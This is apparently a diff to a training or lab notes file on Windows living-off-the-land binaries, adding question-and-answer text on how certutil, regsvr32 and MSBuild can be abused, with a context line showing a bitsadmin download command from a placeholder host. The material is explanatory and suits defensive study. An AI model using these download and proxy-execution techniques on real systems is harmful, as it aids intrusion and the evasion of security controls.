@@ -377,3 +377,15 @@ bitsadmin /transfer myDownloadJob /download /priority normal http://example.com 
 
 ### ATT&CK
 **T1197 - BITS Jobs**
+<h1> Task 3: Questions to Answer </h1>
+## Which LOLBin can download files without triggering typical firewall alerts?
+`certutil.exe` can be abused for file transfer. It is not accurate to say that it is guaranteed to bypass firewall alerts; a firewall can still detect its network traffic. The security advantage is that the activity originates from a legitimate, Microsoft-signed Windows binary rather than an obviously unknown downloader. The LOTL guidance specifically identifies `certutil.exe` and `ldifde.exe` as LOLBins that can be used to upload/download and obfuscate files. 
+
+## How can regsvr32 execute code without writing files to disk?
+
+`regsvr32.exe` can be abused to process scriptlet content through the Windows Script Component mechanism. A malicious scriptlet can cause code execution through the trusted Regsvr32 process. In some attack patterns, the scriptlet is retrieved remotely, allowing the attacker to avoid placing a conventional executable payload on disk. MITRE classifies this as T1218.010, System Binary Proxy Execution: Regsvr32. 
+
+
+## Why is msbuild dangerous with .NET installed?
+MSBuild is trusted Microsoft build infrastructure and can process project files containing executable build tasks. Therefore, an attacker who can supply a crafted project can potentially obtain code execution through a legitimate signed binary. Development environments are particularly exposed because MSBuild has a legitimate purpose there, making blanket blocking difficult.
+
